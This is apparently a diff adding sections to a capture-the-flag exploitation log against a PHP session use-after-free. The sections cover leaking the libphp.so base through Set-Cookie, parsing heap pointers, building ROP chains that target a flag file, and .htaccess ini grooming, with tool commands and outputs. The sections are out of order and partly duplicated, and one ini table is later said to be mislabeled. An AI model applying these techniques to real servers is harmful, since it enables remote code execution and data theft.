@@ -5098,3 +5098,329 @@ The upstream PoC's own stage 1 shape also misses on the current instance: two at
 
 Working set for remote work stays `-plain -huge 512 -n 841 -ulen 4096 -foff 0` with `-fsize` in the small
 range; `-huge 32` rows broken-pipe over the TLS bridge while 512 MiB answers in 8-101 s.
+
+## 128. The leak switch is presenting no Cookie id at all (2026-12-03 16:02)
+
+Private lab `tmp/lab2` (port 8371, plain HTTP, TLS front `socat` on 8447), shape `-huge 64 -n 841 -ulen 4096`, `.htaccess` = base + `php_value session.use_strict_mode "0"`:
+
+| shape | result |
+| --- | --- |
+| no `-sid`, no `-ck` | `cookie=4096 mode=0x7f1677c00000 hits=99 LEAK` at `t=0.3s` |
+| `-sid deadbeefcafebabe0123456789abcdef -ck 32` | `cookie=32 mode=0x0 hits=0` at `t=0.3s` |
+| `-plain` (with or without `-sid`/`-ck`) | `perr=write tcp ...: broken pipe t=0.2s` |
+
+Two conclusions that correct section 127.
+
+1. `-plain` is only a transport property. Through every `socat` front (8444 instance, 8446 instance, 8447 lab) and direct TLS to `...:1337` it costs the row with a broken pipe. It is not part of the leak recipe.
+2. What puts the printed string in the freed block is *letting PHP invent the session id*. When we present our own id in the `Cookie`, that block stays alive and the server prints 32 characters.
+
+Same shape under strict mode 1 prints `cookie=32` with an unrelated random hex id, so strict 0 plus a server-generated id is the working combination in the lab.
+
+Driver gain: `-show` now also prints `pcname=` and `ccname=`, the cookie names the producer and consumer answered with. On the instance the producer never sets a cookie (`pcname=""`) and only the consumer's reply carries `PHPSESSID`, freshly random per row.
+
+Remote rows with the same shape are flat: `-huge 512 -n 841 -ulen 4096` gives `prod=200 cons=200 cookie=32 mode=0x0 hits=0` at `t=5.6s` and `t=27.2s`. `PUT /.htaccess` now answers `403`, so the probe lines have to be written before whatever resets them.
+
+## 129. `-ckdump` captures the whole leaked string, and it carries more than the base (2026-12-03 16:06)
+
+`dgwsleak` gained `-ckdump <prefix>`: on every row whose cookie exceeds 32 bytes it writes the decoded
+cookie to `<prefix>-<pair>-<len>.bin`. Built, mirrored (`MIRROR-OK`), and used in the private lab under
+strict 0 with `-huge 64 -n 841 -ulen 4096`: one row at `t=0.3s` wrote `tmp/labck-0-4096.bin`, 4096 bytes.
+
+The dump is not just the mode word. After 48 bytes of `L`/`A` filler it holds a run of 16-byte records,
+each eight bytes of hash followed by an eight-byte pointer, separated by 16 bytes of `V`:
+
+```
+00000030: e1d6 8974 4093 e8d3 a070 ca77 167f 0000   -> 0x7f1677ca70a0
+00000060: 0f9b 197e 2a5b f1ca c070 ca77 167f 0000   -> 0x7f1677ca70c0
+00000090: e1d6 8974 4093 e823 f070 ca77 167f 0000   -> 0x7f1677ca70f2(?)
+```
+
+Every pointer is inside `libphp.so`, which is mapped at `0x7f1677c00000`, so the same 4096 bytes that
+give the base also give `base+0xa70xx` style targets. That is the measured placement stage 2 has been
+assuming from the ASLR-off lab: section 122 recorded the chain text at a fixed `0x7ffff7001718`, and
+this dump is the address-randomised equivalent of the same block.
+
+Open sweep, still running at the time of writing, all rows `prod=200 cons=200 cookie=32 mode=0x0 hits=0`:
+`-ulen` 56, 64, 128, 256, 512, 1024, 2048, 8192, 16384 (`tmp/remul.tsv`), the untried knobs
+`-chunk -predup -pgap -warmup -rotate -churn -foff -keepalive -delay -fill` (`tmp/remknobs.tsv`),
+progress value lengths `-pvlen 32 128 512 2048` with `-foff 8 16` and `-fsize 4096` (`tmp/rempv.tsv`),
+and `-ulen` 4096/8192 at `-n` 841/4096 (`tmp/remnp.tsv`).
+
+## 130. Leak content is self-sufficient: base plus value chunks (2026-12-03, late)
+
+New driver capability: `dgwsleak -ckdump <prefix>` writes the decoded `Set-Cookie` value to
+`<prefix>-<pair>-<len>.bin` whenever the cookie exceeds 32 bytes, so a leak can be parsed offline.
+First use captured the private-lab leak in 0.3 s: `tmp/labck-0-4096.bin`, 4096 bytes.
+
+New analysis tool `bin/leakparse` (`tmp/leakparse/main.go`, mirrored to
+`solver/leakparse.go`) walks a captured leak eight bytes at a time and reports every word that
+looks like a user-space pointer, with its offset, its distance to the page-aligned base, and the
+delta to the previous pointer. It also histograms the deltas.
+
+Result for the private lab (`tmp/lab2`, `session.use_strict_mode 0`, shape `-huge 64 -n 841
+-ulen 4096`): 99 pointer-shaped words starting at offset 0x38, all inside `libphp.so`
+(base `0x7f1677c00000`, range `+0xa70a0` to `+0xa7fc0`), laid out as 16-byte hash-plus-pointer
+records. Consecutive deltas are only 0x10, 0x20, 0x30, 0x40 and 0x50 (histogram
+0x20 x24, 0x30 x24, 0x10 x12, 0x40 x12, 0x00 x12, 0x50 x12).
+
+Consequence: one leak answers both unknowns. The mode word gives the `libphp.so` base, and the
+pointer run gives the real value-chunk addresses, so `chainbuild -stage chain` can take
+`-vals tmp/lab/vals-lab2.txt` instead of the modelled `-stride 0x68` layout. That build produced
+`tmp/lab/spec-chain-lab2b.json` and `tmp/lab/ck-lab2b.hex` (624 bytes) whose value slots hold
+live addresses: `value[20]` carries the flag path text, `value[4]` and `value[6]` carry
+`0x7f1677d8b8f6`, and the buffer pointer is `0x7f1677ca7410`.
+
+Stage two in the lab still prints the static page: `labfuzz -host 127.0.0.1:8447 -tls -mode mix
+-cmode get -size 1048576 -repeat 1 -ckgroom 26 -cklen 24 -ckseq <chain hex> -ckurl -chunked`
+returns `200 3431 865d9a2f3a09e5bd` for the producer and all three consumers, and a groom sweep
+over `-ckgroom` 0, 8, 16, 20, 24, 26, 28, 30 keeps `Set-Cookie` at 32 hex characters with no
+`NC3{` in any header or body. The chain therefore has not reached the value slot yet.
+
+Remote instance state, fresh pod, about 700 rows: every row is `cookie=32 mode=0x0 hits=0` with
+`ccname=PHPSESSID` and an empty producer cookie. Flat over `-ulen` 24 to 16384, `-huge` 8/64/512,
+`-n` 841/2048/4096, `-foff` 0 to 128, `-cn` 8/24/64 with `-clen` 24/40, `-gn` 2 to 48 with
+`-glen` 24 to 96, `-pvlen` 3 to 2048, and the `-pname` names `NC3PROGRESS`,
+`PHP_SESSION_UPLOAD_PROGRESS`, `UPLOAD_PROGRESS`, `task`, `upload_progress`. Rows now cost 2 to
+15 seconds, so a full axis is affordable.
+
+The writable ini surface on this pod is fixed: `PUT /.htaccess` answers 403 on eight consecutive
+tries, `PUT /.user.ini` and `PUT /probe.txt` answer 405, and `PUT /index.php` answers 200. The
+remote therefore keeps `session.use_strict_mode 1`, which is the setting under which the lab also
+prints `cookie=32`. The open question is whether a request-side allocation can push the generated
+session-id string into the freed upload-progress bucket without an ini change.
+
+## 148. `-fill` is a length, `-huge 32` is the cheap remote row, and the two containers disagree
+
+Corrected knob reading. `-fill` is the **consumer filler field length in bytes** (default 48,
+minimum 6), not a fill character (`tmp/dgwsleak/main.go:567`). The leaked row printed with
+`-fill 48` begins `cookie_prefix="LAAAAAAAA…\x15<4ul\xa0p\xcaw\x16\x7f\x00\x00"`, so our filler
+run sits at the start of the printed string and the leftover heap with pointers follows it. This
+matters because the filler length is what decides how many bytes of the reused slot stay ours and
+how many are the neighbours we want to read.
+
+Cheap remote shape. Over the TLS bridge, `-huge 32` **without** `-plain` gives `prod=200 cons=200`
+rows in **1 to 3 seconds**. `-huge 512` rows cost 34 to 58 seconds, and `-plain` rows broken-pipe
+at 0.3 to 0.6 seconds. Every remote axis should now be swept at `-huge 32 -ulen 4096`, which makes
+a few hundred tuples affordable inside one lease. One exception: `-ulen 32` makes the producer
+broken-pipe (`prod=0 perr=broken pipe`) while `-ulen 4096` is clean.
+
+Remote grids, all `cookie=32 decoded=32 mode=0x0 hits=0` with a pure-hex cookie:
+
+| sweep | file | rows |
+| --- | --- | --- |
+| `-fill` {48,24,96} x `-fsize` {8..128, 18 values} at `-huge 32 -ulen 4096 -foff 0` | `tmp/instgrid.tsv` | 54 |
+| `-fsize` {8,12,24,28,36,40,48,56,72,79} at the exact lab tuple `-huge 32 -n 841 -ulen 4096 -foff 0` | `tmp/insth32.tsv` | 10 |
+| `-fill` 8..256 at `-huge 512 -ulen 4096 -fsize 24` | `tmp/instfill2.tsv` | 16 |
+| `-ulen` {64..16384} x `-fsize` {8,24,40,56,72,79} | `tmp/instulgrid.tsv` | 54 |
+
+The printed 32 characters really are a session id and not a short leak: `-show` on a verified row
+prints `cookie_prefix="2f370d379cce90061a5b8504a98c656d" ccname="PHPSESSID"`, i.e. lowercase hex.
+
+Session-id knobs do not move the observable. `-sid` sets the id the producer posts (`main.go:595`),
+and `-ck` presents an id in the `Cookie` header (`main.go:348` to `357`). Posting a 4096-character
+id made of `chr(1)`, `chr(2)`, `chr(3)`, `chr(4)`, `chr(5)`, `chr(32)` or `chr(65)`, and the 36-char
+string `0123456789abcdef0123456789abcdefcafe`, all return `cookie=32` hex. `-ck` with 4096 copies of
+byte 0x01, 0x02 or 0x04 gives `prod=0 perr=connection reset by peer`, while byte 0x00 and `Z` return
+`cookie=32`. So under strict mode the printed string is always the regenerated 32-character id,
+whatever we submit.
+
+New config evidence from the containers themselves, which beats the notes. `docker exec <c> php -i`
+on the two containers we run:
+
+| setting | `dgws8426` (challenge image, `htdocs/live.php` 3431 B) | `php2shell-8426` (upstream PoC lab) |
+| --- | --- | --- |
+| `session.use_strict_mode` | **Off** | **On** |
+| `session.use_only_cookies` | **On** | **Off** |
+| `session.save_path` | no value | `/tmp` |
+| `session.sid_length` / `sid_bits_per_character` | 32 / 4 | 32 / 4 |
+| `session.serialize_handler` | php | php |
+| `session.upload_progress.enabled` / `.cleanup` | On / On | On / On |
+| `memory_limit` | **128M** | **8M** |
+| `post_max_size` / `upload_max_filesize` | **8M / 2M** | **64M / 64M** |
+| `output_buffering`, `max_input_vars` | 0, 1000 | 0, 1000 |
+| extra ini | only `docker-php-ext-{sodium,opcache}.ini` | `conf.d/zz-php2shell.ini` |
+
+The upstream lab's `zz-php2shell.ini` is `display_errors Off`, `error_reporting E_ALL`,
+`memory_limit 8M`, `post_max_size 64M`, `upload_max_filesize 64M`, `session.save_path "/tmp"`,
+`session.use_strict_mode 1`, `session.use_cookies 1`, `session.upload_progress.enabled On`,
+`.cleanup On`, `session.auto_start 0`, `output_buffering 0`, `max_input_vars 1000`,
+`session.use_only_cookies 0`.
+
+That means the two labs differ in four settings at once, so the earlier "strict mode is the switch"
+conclusion (section 147) is only half controlled: it shows strict On versus Off changes the
+observable, but it does not exclude `use_only_cookies`, `memory_limit` or `save_path` as the real
+switch, because those also differ between the container that leaks and the container that does not.
+The next lab experiment should therefore ablate one setting at a time against the container we
+control (`php2shell-8426`, port 8089, bridged at 8443 and 8445) rather than adding more remote grids.
+
+The page itself offers no second channel: `work/index.php` (3431 B) contains no `<?php`, no `echo`,
+no `$_SESSION`, `$_GET` or `$_POST`, so the `Set-Cookie` header is the only observable.
+
+## 131. Leak model refined; remote flatness continues (2026-12-03 16:18Z)
+
+Model correction from the private lab (`tmp/lab2`, TLS front 8447). The string the
+server puts in `Set-Cookie` is the id PHP generates for the request, not a buffer we
+choose. Its reported length is read from the `zend_string` header of the chunk that
+generation landed in, so the length is a probe of the allocator state:
+
+| request shape | cookie length | meaning |
+| --- | --- | --- |
+| no `Cookie:` header, `-huge 64 -n 841 -ulen 4096` | 4096 | generation reused the freed `arData` chunk, so the reply prints its 4096 bytes |
+| `-sid … -ck 32` | 32 | PHP copies our id, so we read our own 32 characters back |
+
+`bin/leakparse` on the captured 4096-byte reply (`tmp/labck-0-4096.bin`, 99 pointer-shaped
+words from offset 0x38) shows a 16-byte hash+pointer record layout inside `libphp.so` at
+`base+0xa70a0` … `base+0xa7fc0`, i.e. the leak returns the serialized session hash itself.
+Deltas between consecutive pointers repeat as 0x10/0x20/0x30/0x40/0x50, so one reply gives
+both the `libphp.so` base and the addresses of the value chunks the chain must target.
+
+Groom placement test: `-ckseq` of 40 `A` bytes with `-ckgroom` 0/4/8/12/16/20/24/26/28/32/40
+returns a fresh 32-hex `PHPSESSID` every time, never our characters. So the groomed cookie
+strings are not the chunk the printed id comes from; they only shift allocator state.
+
+Remote (`…8c26bda6ba880cb3…:1337`, bridges 8444 and 8446). Added to the flat list in
+section 130, all `cookie=32 mode=0x0 hits=0`:
+
+- fresh worker pool after `instance 26 terminate && create` (lease now 17:16:24Z): the first
+  five rows on the new pool, `-huge` 8/64/512 with `-ulen` 512/2048/4096/8192 and `-n` 841/2048/4096
+- `-pairs` 8 and 24 (eight or 24 producer/consumer pairs on the same keepalive connection,
+  so the freed chunk and the id allocation share a worker)
+- `-cn` 8/16/24/96/192 with `-clen` 24/28/32/40 (many small cookie allocations to exhaust the
+  small free lists before the id is generated), with and without `-gn`/`-glen` grooming
+- `-ulen` across the bucket cliff: 296, 304, 312, 320, 336, 368, 400, 464, 528, 600
+  (`session` chunk size classes change at 304 bytes)
+- `-ppos` 0/2, `-fparts` 2/4, `-chunk` 4096/65536, `-fname data -fsize 4096`
+
+Response bodies carry no pointers either: `bin/leakparse` on `tmp/rembody.pro` (3666 B) and
+`tmp/rembody.con` (3730 B) reports no pointer-shaped words, so `Set-Cookie` is still the only
+observable. Rows near 0.2-0.5 s with `prod=0 cons=0` and `perr=…broken pipe` or
+`connection reset by peer` are transport failures through the socat bridge, not rungs.
+
+## 132. Which knobs decide the leak, and the two stages in one picture
+
+The leak switch is a single request property, confirmed by A/B on the private lab:
+
+| request | result |
+| --- | --- |
+| no `Cookie:` header at all | `cookie=4096 mode=0x7f1677c00000 hits=99 LEAK` in 0.3 s |
+| `-sid deadbeefcafebabe0123456789abcdef -ck 32` | `cookie=32 mode=0x0 hits=0` |
+| `-plain` (chunked off) | `perr=…broken pipe` through every socat front and direct TLS |
+
+So: let PHP invent the session id, and the id string is allocated into the chunk the
+producer request freed, which is what makes the reply long. `-ulen` then picks that chunk
+size, which is why `-ulen` moves the cookie length in the lab. `-plain` is only a transport
+property of the driver (chunked versus one write); it changes which front the request
+survives, not the leak.
+
+Stage 2 with measured addresses, on the same lab: `bin/leakparse` wrote the 99 value
+addresses to `tmp/lab/vals-lab2b.txt`, and
+
+```
+bin/chainbuild -stage chain -base 0x7f1677c00000 -heap 0x7f1677ca7000 -stride 0x20 -voff 0 \
+  -vals tmp/lab/vals-lab2b.txt -flag-path /tmp/flag.txt \
+  -out tmp/lab/spec-chain-lab2c.json -out-hex tmp/lab/ck-lab2c.hex
+```
+
+produced a 624-byte chain whose `value[20]` carries the `/tmp/flag.txt` text and whose
+gadgets resolve into `libphp.so` (`0x7f1677d8b8f6`, buffer `0x7f1677ca7410`). Firing it with
+`bin/labfuzz … -ckseq $(cat tmp/lab/ck-lab2c.hex) -ckgroom 26 -cklen 24 -ckurl -chunked`
+returns the static-page digest `865d9a2f3a09e5bd` (3431 bytes) for producer and all three
+consumers, with `Set-Cookie: PHPSESSID=<32 hex>; path=/` and no `NC3{` in header or body,
+the same digest as the unmodified cookie runs. So the chain is well formed but is not yet
+being executed: the value chunks the measured pointers name are not the chunks the cookie
+text lands in. Next lever is `-ckhead`/`-cktail`/`-ckmid`/`-ckphase` placement against the
+dumped headers, not more length grids.
+
+Remote additions to the flat list, all `cookie=32 mode=0x0 hits=0`: `-ulen` 296, 304, 312,
+320, 336, 368, 400, 464, 528, 600. The remote ini surface is unchanged this lease:
+`PUT /.htaccess` answers 403, `PUT /probe.txt` and `/.user.ini` answer 405, so the per-dir
+ini set stays fixed while the lease runs.
+
+## 133 - stage 2 parses cleanly once each php_value starts with a non-NUL byte
+
+The 500/571 rows were an Apache argument-count problem, not the ROP: a 24-byte value
+whose first byte is 0x00 (`php_value session.referer_check "^@..."`) is stored as the empty
+string, and `php_value takes two arguments, PHP Value Modifier` aborts the request. Values
+with NULs only *after* byte 0 parse fine, so the rule is one non-zero leading byte per
+chain value, and the two zero high bytes of each canonical pointer are free.
+
+`tmp/lab/spec-chain-fix.json` sets byte 0 of values 0..3 (they are the unused mode words at
+entry+0x00 and +0x18) to 1 and pads bytes 16..23 with `A`. Firing through the private lab:
+
+```
+rep=0 size=1048576 prod 200 3431 865d9a2f3a09e5bd | c0 ERR unexpected EOF
+```
+
+The producer answers the static 3431-byte page and the consumer's worker dies mid-response,
+which is the UAF plus corrupted-`zend_ini_entry` restore firing on the measured layout. The
+body is still the static page, so `php_printf` has not been reached yet: the callback is
+reading the entry, but the format string / value pair at entry+0x08 and +0x10 is not the
+`php_printf` + format-string combination the model assumes.
+
+`chainbuild` gained `-ptrbytes`-style 6-byte pointer writes (`putAbs` honours `ptrBytes`) for
+layouts where the two zero high bytes cost too much of the 24-byte value.
+
+## 149. PUT is not a solve path, the container labs are PHP 8.4.26, and `-rand` search mode (2026-12-03 16:23Z)
+
+Three facts that were assumed and are now measured.
+
+**PUT only rewrites `index.php` and does not change what is served.** With the TLS bridge
+on 8444: `PUT /p<ts>.php` with a `<?php … ?>` body returns `404`, and `PUT /index.php`
+returns `200` while the following `GET /index.php` still serves the same 3431-byte 1998
+page (verified by `wc -c`). So the writable-looking `PUT` is not a shortcut around the
+heap chain; the leak is still the only route to code execution.
+
+**Both container labs run PHP 8.4.26, the instance reports PHP/8.5.11.**
+
+```
+docker exec php2shell-8426 php -v   → PHP 8.4.26 (cli) (built: Oct 21 2026) (NTS)
+docker exec dgws8426       php -v   → PHP 8.4.26 (cli) (built: Oct 21 2026) (NTS)
+instance X-Powered-By               → PHP/8.5.11
+```
+
+That gap matters for every layout conclusion: `zend_mm` block sizes and the allocation
+order inside `php_session_track_init()` are versioned code, so a free-list position found
+in a 8.4.26 container does not have to be the same slot on 8.5.11.
+
+**The ini comparison of §148 had the labels the wrong way round.** Re-read from the
+running containers (`docker exec <c> php -i`, 16:21Z):
+
+| setting | `dgws8426` (challenge image) | `php2shell-8426` (upstream PoC lab) |
+|---|---|---|
+| `session.use_strict_mode` | **Off** | **On** |
+| `session.use_only_cookies` | On | Off |
+| `session.save_path` | no value | `/tmp` |
+| `memory_limit` | 128M | 8M |
+| `post_max_size` / `upload_max_filesize` | 8M / 2M | 64M / 64M |
+| `session.sid_length` / `sid_bits_per_character` | 32 / 4 | 32 / 4 |
+
+Under strict mode the accepted id is exactly `sid_length` bytes with every byte `& ~0x7F`
+below `sid_bits_per_character`, i.e. bytes 0-4 or 128-132. Probing the instance with a
+32-byte Cookie id of each class (`-ck` with 32 copies of byte 0,1,2,3,4,5,128,131,132,90)
+gives `cookie=32` for all ten rows, so the id content is not the lever either.
+
+**The private lab is ini-groomed, which is the likeliest reason it leaks and the instance
+does not.** `tmp/lab2/htdocs/.htaccess` sets about 26 `php_value` strings of 24 or 32
+characters each (`session.name`, `session.save_path`, `session.serialize_handler`,
+`session.referer_check`, `session.cookie_path`, `include_path`, `default_charset`,
+`session.upload_progress.prefix/name`, `session.sid_length`, `gc_*`, …), several of them
+holding bytes copied out of a previously leaked cookie, plus `memory_limit 4096M`,
+`post_max_size 3G`, `upload_max_filesize 3G` and
+`session.serialize_handler php_serialize`. Every one of those strings is allocated in the
+request arena at module-init time, so the lab enters `session_start()` with a free list
+the instance never has. That is a plausible single explanation for the lab-only 4096-byte
+print, and it is not reachable through the request.
+
+**Harness: `dgwsleak` gained a randomised layout search.** `-rand N -seed S` draws a fresh
+combination per row over `huge` (8-512 MB), `ulen` (0x18-0x4000, 26 values), `n`, `fill`,
+`fsize`, `foff`, `pvlen`, `fparts`, `cn`/`clen`, `gn`/`glen` and the Cookie-id length
+(0, 24, 32, 40, 64, 128, 256, 1024, 4096 of `Z`, `A`, 0x00, 0x04, 0x80, 0x84), and posts a
+fresh 32-hex id each row so the serialized-session chunk is not pinned to one size. Two
+robustness fixes came out of the first run: the keep-alive connection is re-dialled after
+any broken row (before that, one reset made every later row report `connection reset by
+peer`), and `-show` now prints the cookie only on rows that are not plain 32-char hex, so
+the log stays readable. A row is tagged `near` when the cookie is longer than 32 **or**
+contains a byte outside `[0-9a-f]`.
+
+Runs: `tmp/instrand.tsv` (400 rows, seed 1, before the re-dial fix), `tmp/instrand2.tsv`
+(250 rows, seed 7, with re-dial and the Cookie-id axis).
